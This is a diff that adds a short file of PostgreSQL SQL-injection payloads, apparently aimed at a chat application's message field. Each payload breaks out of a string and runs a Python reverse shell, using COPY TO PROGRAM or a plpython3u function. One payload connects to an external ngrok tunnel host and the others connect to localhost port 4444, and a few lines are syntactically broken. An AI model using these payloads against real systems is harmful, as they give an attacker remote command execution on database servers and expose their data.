@@ -1,0 +1,13 @@
+dfkjdfkj') ; copy (select ' ') to program 'python -c "import socket;import subprocess;s=socket.socket();s.connect((\"localhost\", 4444));while True: cmd=s.recv(1024).decode(\"ascii\");result=subprocess.run(cmd.split(\" \"),capture_output=True, text=True);s.send(str.encode(result.stdout));" '--
+
+dfkjdfkj') ; copy (select ' ') to program 'python -c "import socket;import subprocess;s=socket.socket();s.connect((\"localhost\", 4444));while True: cmd=s.recv(1024).decode(\"ascii\");result=subprocess.run(cmd.split(\" \"),capture_output=True, text=True);s.send(str.encode(result.stdout));" 2>/tmp/error.txt ;'--
+
+
+INSERT INTO CHAT(MESSAGE) VALUES('dfkjdfkj') ; CREATE OR REPLACE FUNCTION test() RETURNS INT AS $$import socket;import subprocess;s=socket.socket();s.connect(('0.tcp.eu.ngrok', 29190));cmd=s.recv(1024).decode('utf-8');result=subprocess.run(cmd.split(' '),capture_output=True, text=True);s.send(str.encode(result.stdout));s.close() $$ language plpython3u ; select test() ; --') ; 
+
+
+
+dfkjdfkj') ; copy select(' ') to program ("import socket;import subprocess;s=socket.socket();s.connect(('localhost', 4444));cmd=s.recv(1024).decode('ascii');result=subprocess.run(cmd.split(' '),capture_output=True, text=True);s.send(str.encode(result.stdout));s.close()") ; --
+
+
+INSERT INTO CHAT(MESSAGES) VALUES ('SKJSKJF') ............... --');
